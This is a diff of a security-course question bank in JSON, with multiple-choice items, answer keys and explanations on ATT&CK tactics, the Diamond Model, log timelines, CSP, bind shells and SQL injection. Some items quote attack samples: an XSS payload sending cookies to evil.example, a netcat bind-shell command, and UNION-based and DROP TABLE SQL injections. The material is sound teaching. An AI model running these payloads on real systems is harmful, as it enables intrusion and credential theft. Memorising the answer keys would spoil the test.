-  "details": "The access control matrix can be stored in two ways:\n- As access control lists (ACL): for each object, a list of who may do what. The system asks who you are and looks in the list.\n- As capabilities: each subject has tickets, which say what the holder may do with an object. The system asks to see the ticket.\n\nThe link is a ticket:\n- It points to one object, the document, and gives one right, to read.\n- The service does not ask who the reader is, only whether the code is right.\n- It can be forwarded, just as Stallings writes that tickets may be lent or given to others.\n- It must be unforgeable. Here this is achieved with a long random code, which nobody can guess.\n\nThe weakness is the same as for capabilities in general. It is hard to find out who has access to the document, and hard to remove one reader. Alice can only cancel the whole link.\n\nWhy the others are wrong:\n- There is no list of names, and the reader is anonymous.\n- With RBAC, an administrator gives users roles, and the system must know the user in order to find the role.\n- In mandatory access control the system's policy decides. Here Alice decides herself by sharing the link, so it is discretionary.\n\nExam tip: an ACL is a column of the matrix and is stored with the object. A capability list is a row and belongs to the subject.",
-  "slides": "L7 aac24 s.35-38",
-  "book": "slides only; Stallings §4.3 (ac.md p.6-9)"
- },
- {
-  "id": "fw-021",
+  "id": "fw-024",
   "subject": "fw",
-  "added": "2026-12-27",
-  "question": "An attacker has logged in to a company's cloud system with a stolen account. The attacker now lists all user accounts and finds out which of them belong to administrators. Which MITRE ATT&CK tactic is this?",
+  "added": "2026-12-28",
+  "question": "An energy company secretly pays a group of hackers to break into a competitor. The group writes its own malware, breaks in and copies the competitor's plans, which the energy company uses to win a contract. How is this described in the Diamond Model?",
   "options": [
-   "Collection, since the attacker gathers data that belongs to the company.",
-   "Credential Access, since the attacker is working with the users' accounts.",
-   "Reconnaissance, since the attacker gathers information for the next steps.",
-   "Discovery, since the attacker explores the company's system from the inside."
+   "The group is the capability that is used, and the energy company alone is the adversary.",
+   "The group is type 2 infrastructure, since it stands between the energy company and the victim.",
+   "Both are part of the adversary: the group is the operator, and the energy company is the customer.",
+   "The group is the adversary, and the energy company is a second victim, since it received the plans."
   ],
-  "answer": 3,
-  "explanation": "Both Reconnaissance and Discovery are about learning more. Reconnaissance is done before the attacker has access, for example on LinkedIn. Discovery is done from inside the system. No passwords are stolen here, and the list is not the goal of the attack.",
-  "details": "In MITRE ATT&CK a tactic is the attacker's goal at a certain step, the 'why'. Several tactics are about information, and they are easy to confuse:\n- Reconnaissance: gather information that can help to plan the attack, typically from the outside. The lecture's example is finding an employee's name and interests on social media.\n- Discovery: get a better understanding of the target's system after gaining access. The lecture's example is finding the accounts of the IT administrator and the director in the cloud system.\n- Credential Access: steal passwords, keys and the like.\n- Collection: gather the data that the attack is about, such as emails or documents.\n\nIn the scenario the attacker is logged in and looks around, in order to choose the next target. That is Discovery, and the technique is Account Discovery (T1087).\n\nWhy the others are wrong:\n- It is information for the next steps, but it is found from inside with a stolen account, not before the attack.\n- The attacker sees which accounts exist, but does not get their passwords.\n- The list of users is a means and not the target. If the attacker downloaded the customer files, it would be Collection.\n\nExam tip: ask where the attacker is standing. Outside is Reconnaissance, inside is Discovery. Then ask what is taken: knowledge about the system, passwords, or the data itself.",
-  "slides": "L8 fw26 s.23-24, s.31-34",
+  "answer": 2,
+  "explanation": "The adversary operator carries out the attack, and the adversary customer benefits from it. They can be the same or, as here, two different parties. The malware is the capability, and the competitor is the victim.",
+  "details": "The Diamond Model describes an intrusion with four features: an adversary deploys a capability over infrastructure against a victim. The adversary can be divided into two roles:\n- Adversary operator: the one who actually carries out the intrusion.\n- Adversary customer: the one who benefits from the result.\n\nOften it is the same party, but not here. The group does the work, and the energy company gets the plans. The difference matters for the investigation. The technical traces lead to the group, while the motive leads to the energy company. If you find only the operator, you do not know who will order the next attack.\n\nThe rest of the scenario:\n- Capability: the malware that the group has written.\n- Infrastructure: the servers and addresses that the group used. They are not mentioned.\n- Victim: the competitor, with its plans as the asset.\n\nWhy the others are wrong:\n- A capability is a tool or a technique. The people who use it belong to the adversary.\n- A victim is the one who is attacked. The energy company ordered the attack.\n- Type 2 infrastructure is a device or an account that belongs to an intermediary, for example a hacked server. It is not the attackers themselves.\n\nExam tip: ask who does it, and ask who gains from it. The two answers can be different.",
+  "slides": "L8 fw26 s.4-11 (image slides), especially s.7",
+  "book": "slides only (Diamond Model paper §4)"
+ },
+ {
+  "id": "fw-025",
+  "subject": "fw",
+  "added": "2026-12-28",
+  "question": "Malware has just been started on an employee's laptop. The first thing it does is to add itself to the list of programs that Windows starts each time the user logs in. Which MITRE ATT&CK tactic does this step serve best?",
+  "options": [
+   "Execution, since the malware makes Windows run the attacker's program on the laptop.",
+   "Initial Access, since the malware makes sure that the attacker can get into the laptop.",
+   "Persistence, since the attacker will still have access after the laptop has been restarted.",
+   "Command and Control, since the malware decides which programs the laptop will start."
+  ],
+  "answer": 2,
+  "explanation": "A tactic is the attacker's goal. The program is already running, so the purpose of the change is to run again after a restart or a new login. This is keeping the foothold, which ATT&CK calls Persistence.",
+  "details": "In MITRE ATT&CK, a tactic describes why the attacker does something, and a technique describes how. To find the tactic, ask what the step achieves.\n\nThe malware runs already. If the laptop is turned off, a normal program is gone from memory. By adding itself to the list of programs that start at login, the malware makes sure that it comes back. The slides describe the goal of Persistence as maintaining the initial foothold for future access. In ATT&CK this technique is called Registry Run Keys / Startup Folder. The NovaTech case in the slides has an autorun registry key of this kind.\n\nAnother way to get persistence is to use a valid account with a stolen password. It needs no malware, and may therefore be harder to detect.\n\nWhy the others are wrong:\n- Execution is to get the attacker's code to run, for example when the user opens an infected file. That has already happened.\n- Initial Access is the first way in, for example a phishing email. The attacker is already inside.\n- Command and Control is the communication between the infected machine and the attacker. The step does not communicate with anyone.\n\nFor the investigator, the list of startup programs is therefore a good place to look for traces.\n\nExam tip: the same action can serve more than one tactic. Choose the one that explains why it was done at this point.",
+  "slides": "L8 fw26 s.23, s.26-28, s.35, s.64-68",
   "book": "slides only"
  },
  {
-  "id": "fw-022",
+  "id": "fw-026",
   "subject": "fw",
-  "added": "2026-12-27",
-  "question": "An investigator writes a report about an attack. Which of these sentences is an observation and not an interpretation?",
+  "added": "2026-12-28",
+  "question": "An investigator collects these events. The laptop and the file server use local time, which is UTC + 2 hours. The mail server and the firewall use UTC.\n\nMail server (UTC): 08:05 an email with the file invoice.exe is delivered to Eva\nLaptop (local time): 10:09 invoice.exe is started\nFirewall (UTC): 08:12 the laptop contacts an unknown IP address\nFile server (local time): 09:50 Eva's account opens the folder Contracts\n\nAssume that all clocks are correct. Which conclusion follows from the timeline?",
   "options": [
-   "M. Jensen logged in to the server at 02:14 in order to copy the customer files.",
-   "The attacker stole no files, since the log does not contain any large transfers.",
-   "The server's log shows a login with the account mjensen at 02:14 from the address 10.0.3.17.",
-   "The attack was made by a foreign group, since the malware contains comments in Russian."
+   "The laptop contacted the unknown address before invoice.exe was started, so it must have been infected earlier.",
+   "The folder was opened before the email arrived, so invoice.exe cannot be the cause of that access.",
+   "The folder was opened after the laptop had contacted the unknown address, so the attacker probably did it.",
+   "The events cannot be put in order, since the four logs do not all use the same time zone."
   ],
-  "answer": 2,
-  "explanation": "An observation says what the evidence shows, and where it comes from. The log shows an account and an address, not a person or a motive. The other sentences draw conclusions that could be wrong.",
-  "details": "A stated goal of the lecture is to distinguish observations from interpretation. An observation is what can be read directly from the evidence. An interpretation is what the investigator believes that it means.\n\nThe correct sentence names the source (the server's log) and says only what is in it: an account, a time and an address. Another investigator with the same log would write the same.\n\nWhy the others are interpretations:\n- The log shows the account, not the person. The password may have been stolen, or somebody else may have used Jensen's computer. And no log shows a person's intention.\n- Comments in a certain language are an observation, but the conclusion about who did it is not. An attacker can put in false traces or reuse code written by others.\n- That something is not in the log does not mean that it has not happened. The log may be incomplete or have been changed, and the data may have been sent in small portions or by another route.\n\nInterpretations are necessary, since a report has to explain what happened. But they must be marked as such, with the reasons for them, the uncertainty and other possible explanations. The slides mention being aware of biases, and being open about knowledge gaps.\n\nExam tip: look for words about persons, motives and causes, such as 'in order to' and 'since'. They usually reveal an interpretation. A good next step is to say which further evidence could confirm or refute it.",
-  "slides": "L8 fw26 s.3, s.72-74",
+  "answer": 1,
+  "explanation": "In UTC the order is: folder 07:50, email 08:05, invoice.exe 08:09, unknown address 08:12. The access to the folder came first. The contact with the unknown address fits the malware, since it came three minutes after the start.",
+  "details": "An important part of a digital investigation is to correlate data from several sources and build a timeline. The times must first be converted to the same time zone. Local time is UTC + 2, so subtract two hours to get UTC:\n- File server: 09:50 local = 07:50 UTC, folder opened\n- Mail server: 08:05 UTC, email delivered\n- Laptop: 10:09 local = 08:09 UTC, invoice.exe started\n- Firewall: 08:12 UTC, contact with the unknown address\n\nA cause must come before its effect. The folder was opened 15 minutes before the email arrived, so the program in the email cannot have done it. It may simply be Eva's normal work, or a sign of another, earlier problem. The connection at 08:12 fits well with malware that contacts its command-and-control server after it has been started.\n\nWhy the others are wrong:\n- Two of the answers compare the numbers as they stand in the logs, without converting them. 08:12 then looks earlier than both 09:50 and 10:09, but it is the last event.\n- Different time zones are no problem when one knows them. The question also says that the clocks are correct. In real life, an attacker may have changed a clock, so it is good to compare with logs from other machines.\n\nExam tip: write all times in UTC before drawing any conclusions.",
+  "slides": "L8 fw26 s.40-42, s.60-68, s.71-74",
   "book": "slides only"
  },
  {
-  "id": "fw-023",
-  "subject": "fw",
-  "added": "2026-12-27",
-  "question": "An employee's laptop was probably infected, but the disk was erased and the computer reinstalled before anyone investigated it. The company's firewall has logged the time, the addresses and the amount of data for all connections. The laptop only used HTTPS. What can the investigator expect to learn from the firewall's log?",
-  "options": [
-   "Nothing of value, since both the evidence on the disk and the network data are encrypted.",
-   "Which files the malware opened on the laptop, but not where it sent them afterwards.",
-   "That the laptop sent 4 GB to an unknown address one night, but not which files were sent.",
-   "The full content of the files that were sent, since the firewall has seen all the packets."
-  ],
-  "answer": 2,
-  "explanation": "Network data are evidence of connections and of how much was transferred. Unusually large outgoing traffic is a sign of exfiltration. The files and processes on the laptop are host evidence, and the content was hidden by HTTPS.",
-  "details": "In a digital investigation, different data sources answer different questions. The lecture mentions, among others:\n- Network: connections and transferred data. Look for suspicious addresses, and for large outgoing traffic, which can hint at exfiltration.\n- Host: file changes, processes, connected USB sticks and logins.\n- Email: phishing, senders, recipients and attachments.\n\nIn the scenario the host evidence is gone. The firewall's log is on another machine, and was not affected when the laptop was erased. It contains the time, the addresses and the amount. So it can show that a lot of data went to an unknown address one night, when nobody was working.\n\nWhy the others are wrong:\n- Which files a program opens is only seen on the laptop itself. The firewall sees what goes through the network.\n- The log contains only the time, addresses and amounts, not the packets. And even with the packets, HTTPS would have hidden the content.\n- TLS hides the content, but not that there was a connection, with whom, when, and how much was sent.\n\nThe investigator can go on from here. The unknown address can be searched for in the logs of other machines, to find more victims. This is pivoting.\n\nExam tip: say both what a source shows and what it cannot show. And note that a large transfer is an observation, while exfiltration is an interpretation. It could also have been a backup.",
-  "slides": "L8 fw26 s.52-54, s.70-72",
-  "book": "§36.2 (NIDS and encrypted traffic); otherwise slides only"
- },
- {
-  "id": "pen-021",
+  "id": "pen-024",
   "subject": "pen",
-  "added": "2026-12-27",
-  "question": "A web shop shows customers' reviews without escaping them, so an attacker can store a script in a review. The shop now sets the HttpOnly flag on its session cookie and says: 'Now the attacker's script can do no harm.' Is that correct?",
+  "added": "2026-12-28",
+  "question": "A web shop inserts customers' reviews into its pages without escaping them. The shop sends this header with every page:\n\nContent-Security-Policy: script-src 'self'\n\nAn attacker writes a review that contains:\n\n<script>fetch('https://evil.example/?c=' + document.cookie)</script>\n\nWhat happens when another customer opens the page?",
   "options": [
-   "No, the script can still read the cookie, if it uses another way than document.cookie.",
-   "Yes, since the browser does not run scripts on pages that use HttpOnly cookies.",
-   "Yes, since a script that cannot read the session cookie cannot act as the customer.",
-   "No, the script can still send requests to the shop from the customer's browser, as the customer."
+   "The script is not in the page, since the server removes all scripts that the policy does not allow.",
+   "The script runs, since it is a part of the shop's own page and therefore is covered by the word 'self'.",
+   "The script runs, but the browser stops the request, since evil.example is not covered by the word 'self'.",
+   "The script is in the page, but the browser refuses to run it, since the policy does not allow inline scripts."
   ],
   "answer": 3,
-  "explanation": "HttpOnly only stops scripts from reading the cookie. The browser still attaches the cookie to requests that the script sends to the shop. The error itself must be fixed by escaping the reviews.",
-  "details": "XSS (cross-site scripting) means that an attacker's script runs in the victim's browser as part of the shop's own page. A well-known use is to read document.cookie and send the session cookie to the attacker.\n\nThe flag HttpOnly means that JavaScript cannot read the cookie. So this particular theft is stopped. But look at what the script can still do:\n- It runs on the shop's page, and so it has the shop's origin.\n- It can send a request to the shop, for example to change the delivery address or to place an order.\n- The browser automatically attaches the session cookie. The server sees a request from the logged-in customer.\n- The script can also read the page, or show a false login form.\n\nThe attacker does not need to have the cookie, as long as the script works in the customer's browser.\n\nWhy the others are wrong:\n- The browser hides an HttpOnly cookie from JavaScript in general, and not only from document.cookie.\n- To use a session does not require that you can read the cookie.\n- HttpOnly has nothing to do with whether scripts are run. A Content Security Policy can limit that.\n\nExam tip: distinguish between removing the vulnerability and reducing the damage. Contextual escaping, or textContent, removes XSS. HttpOnly and CSP are extra layers, which is how the slide lists them.",
+  "explanation": "With this policy the browser only runs scripts that are loaded as files from the shop's own address. A script written directly into the HTML is blocked. The hole is still there, so the reviews must also be escaped.",
+  "details": "XSS happens when a page treats a user's data as code. The main defence is contextual escaping: < is turned into &lt;, so that the review is shown as text. Content Security Policy (CSP) is an extra layer of defence.\n\nHow CSP works:\n- The server sends the policy in a header.\n- The browser enforces it, each time a page wants to run a script.\n- script-src 'self' means: run only scripts that are loaded from the page's own origin, such as <script src=\"/cart.js\">.\n- Inline scripts, which are written directly in the HTML, are blocked. The browser cannot know whether the shop or an attacker wrote them.\n\nThe attacker's review is an inline script, so it does not run, and no cookie is sent.\n\nWhy the others are wrong:\n- The server only sends the header and does not change the page. The attacker's code still reaches the browser.\n- 'self' is about the address that a script file is loaded from, and not about the page that the script is written in.\n- The script is stopped before it can make a request. The directive script-src controls which scripts run, and not where data may be sent.\n\nThe attacker can still insert HTML without scripts, such as a false login form. So the shop must fix the error as well.\n\nExam tip: CSP and HttpOnly are defence in depth. They reduce the damage, but they do not replace escaping.",
   "slides": "L9 SEC22_1 s.30-32, s.35",
-  "book": "§20.1, §20.4, §22.1, §22.3-22.4"
+  "book": "§22.3-22.4"
  },
  {
-  "id": "pen-022",
+  "id": "pen-025",
   "subject": "pen",
-  "added": "2026-12-27",
-  "question": "During a pentest you see that a login form uses the method GET. After a login, the address in the browser is:\n\nhttps://shop.example/login?user=alice&password=Sommer2026\n\nWhat is the best assessment?",
+  "added": "2026-12-28",
+  "question": "During a pentest you find a command injection in a web application on the server bob. You use it to run this command on bob:\n\nnc -l -p 4444 -e /bin/sh\n\nWhat do you do next to get a shell, and what could stop you?",
   "options": [
-   "The password is well protected, since HTTPS encrypts everything after the name of the server.",
-   "The password is encrypted on the network, but is left in the browser's history and in server logs.",
-   "The password can be read by others on the network, since TLS does not encrypt the address.",
-   "The login should not work, since a GET request cannot carry data from the user to the server."
-  ],
-  "answer": 1,
-  "explanation": "TLS protects the whole HTTP request on its way, including the path and the parameters. But addresses are stored in many places at both ends. A login should use POST, where the data are in the body of the request.",
-  "details": "HTTP has several methods. GET asks for a resource, and its parameters are placed in the address after the question mark. POST sends data in the body of the request.\n\nFollow the password in the scenario:\n- On the network: the whole HTTP request, with the address, is inside the TLS connection. An eavesdropper sees only which server is contacted, and how much data is sent.\n- In the browser: the address is saved in the history and is visible on the screen. It could be bookmarked or copied to somebody else.\n- On the server: web servers normally write the address of each request in a log. The password is then in clear text in a file, even if it is hashed in the database.\n\nSo the fault is not in the encryption but in where the password is placed. With POST, the password is in the body, which is normally not stored in the history or the log. HTTPS is still necessary, since POST does not encrypt anything.\n\nWhy the others are wrong:\n- TLS encrypts the path and the parameters. Only the name of the server is typically visible.\n- It is right that the network traffic is protected, but it does not follow that the password is protected at both ends.\n- GET cannot have a body according to the textbook, but it can carry data as parameters in the address.\n\nExam tip: ask where the data are stored, and not only how they are sent. The places where addresses are saved are general knowledge, and are not listed on the slides.",
-  "slides": "L9 SEC22_1 s.9-12",
-  "book": "§18.1, §18.4-18.5, §31.1"
- },
- {
-  "id": "pen-023",
-  "subject": "pen",
-  "added": "2026-12-27",
-  "question": "A web shop's product search builds its SQL query by putting the user's text directly into a string. The web application logs in to the database with an account that may only read the table products. The database also has a table with customers. An attacker finds the SQL injection. What is the effect of the limited account?",
-  "options": [
-   "The error is removed, since the database now rejects all queries that contain injected SQL.",
-   "It protects the customers from being deleted, but the attacker can still read all of them.",
-   "It has no effect, since injected SQL is always run with the rights of the administrator.",
-   "The error is still there, but the injected SQL cannot read the customers or delete any table."
+   "Listen on port 4444 on your own machine. A firewall that blocks outgoing traffic from bob stops this.",
+   "Log in to bob with SSH on port 4444. A server that does not allow passwords for SSH stops this.",
+   "Connect to port 4444 on bob. A firewall that blocks only outgoing connections opened by bob stops this.",
+   "Connect to port 4444 on bob. A firewall that allows only incoming traffic to the web ports stops this."
   ],
   "answer": 3,
-  "explanation": "Injected SQL runs with the rights of the database account that the application uses. Least privilege limits the damage to reading products. The vulnerability itself must be removed with a parameterised query.",
-  "details": "In SQL injection the user's text is treated as code. The database cannot see which part of the query was written by the developer and which part by the attacker. It runs the whole query, with the rights of the account that the application has logged in with.\n\nTry three attacks in the scenario:\n- '; DROP TABLE customers; -- is denied, since the account may not delete tables.\n- A query that reads from customers is denied, since the account may only read products.\n- ' OR 1=1 -- works, and shows all rows in products. This could include products that are not yet for sale.\n\nThis is least privilege: the search function needs only to read products, so it gets no other rights. It does not prevent the error, but it limits what the error can be used for.\n\nWhy the others are wrong:\n- The database checks rights, and not whether a query was injected. Queries within the account's rights are still run.\n- Injected SQL does not get higher rights than the application's own queries. The damage is large when the application uses an administrator account.\n- The account may only read products, so the customers can be neither read nor deleted.\n\nExam tip: the right order is to first remove the vulnerability with parameterised queries, such as execute(statement, (value,)), and then add least privilege as defence in depth. The slides mention least privilege as part of the protection against initial access.",
-  "slides": "L9 SEC22_1 s.14, s.23-29, s.36",
-  "book": "§1.6, §17.2-17.5"
+  "explanation": "The option -l makes nc listen, and the command runs on bob. So bob waits for a connection, and you must connect to it: a bind shell. A firewall that blocks incoming connections to unknown ports prevents this.",
+  "details": "Read the command:\n- nc is netcat, a program for simple network connections.\n- -l means listen, and -p 4444 is the port.\n- -e /bin/sh starts a shell and connects it to whoever connects.\n\nThe command runs on bob, so bob is the one who listens. This is a bind shell. On your own machine you run nc -v bob 4444, and your commands are then executed on bob with the rights of the web server, for example www-data.\n\nYour connection comes in to bob from outside. If a firewall allows only ports 80 and 443 into bob, port 4444 cannot be reached. The tester would then try a reverse shell, where bob connects out to the tester.\n\nWhy the others are wrong:\n- Listening on your own machine belongs to a reverse shell. Here nobody would connect to you, since bob is also waiting.\n- With a bind shell you open the connection, and bob only replies. A rule against connections that bob opens itself does not affect it.\n- netcat gives a shell to anyone who connects, without any login. It has nothing to do with SSH. That is also why a bind shell is dangerous to leave behind in a pentest.\n\nExam tip: ask which machine listens. If it is the victim, it is a bind shell. If it is the attacker, it is a reverse shell.",
+  "slides": "L11 sec22-2 s.6-7; L9 SEC22_1 s.19-21",
+  "book": "slides only (shells); §35.2-35.3 (firewalls)"
+ },
+ {
+  "id": "pen-026",
+  "subject": "pen",
+  "added": "2026-12-28",
+  "question": "A web shop shows a product with this code, where id comes from the address of the page:\n\nsql = \"SELECT name, description FROM products WHERE id = \" + escape(id)\n\nThe function escape puts a backslash in front of every quotation mark. An attacker uses this value for id:\n\n0 UNION SELECT username, password FROM users\n\nWhat happens?",
+  "options": [
+   "The attack fails, since a value without quotation marks cannot change the structure of a query.",
+   "The attack works, since the value has no quotation marks to escape. A parameterized query would stop it.",
+   "The attack fails, since the function makes the database read the whole value as ordinary text.",
+   "The attack works, since the function escapes only the first mark. Escaping the value twice would stop it."
+  ],
+  "answer": 1,
+  "explanation": "The value is placed in the query as a number, without quotation marks around it. The attacker does not have to break out of a text string, so the escaping has nothing to do. The query now also returns usernames and passwords.",
+  "details": "SQL injection happens when user input is put into a query and read as code. Escaping tries to prevent this by marking dangerous characters, so that an attacker cannot end a text string.\n\nBut here the input is not in a text string. The finished query is:\n\nSELECT name, description FROM products WHERE id = 0 UNION SELECT username, password FROM users\n\n- The first part finds nothing, if there is no product with number 0.\n- UNION adds the result of the second part. Both parts have two columns, so they fit together.\n- The page now shows usernames and stored passwords where it normally shows names and descriptions.\n\nThe value has no quotation marks, so the function escape changes nothing.\n\nA parameterized query solves the problem: \"... WHERE id = ?\", with id as a separate value. The query is interpreted before the value is inserted, so the value can never become code. It is also a good idea to check that id is a number.\n\nWhy the others are wrong:\n- Escaping does not turn a value into text. That requires quotation marks around it in the query.\n- Words such as UNION and OR change a query without any quotation marks.\n- There are no marks to escape, so escaping twice makes no difference.\n\nExam tip: the course slides call the countermeasure 'sanitize input', but the code on slide 29 is a parameterized query. That is the best answer.",
+  "slides": "L9 SEC22_1 s.19, s.23-29",
+  "book": "§17.2-17.5"
  }
 ]
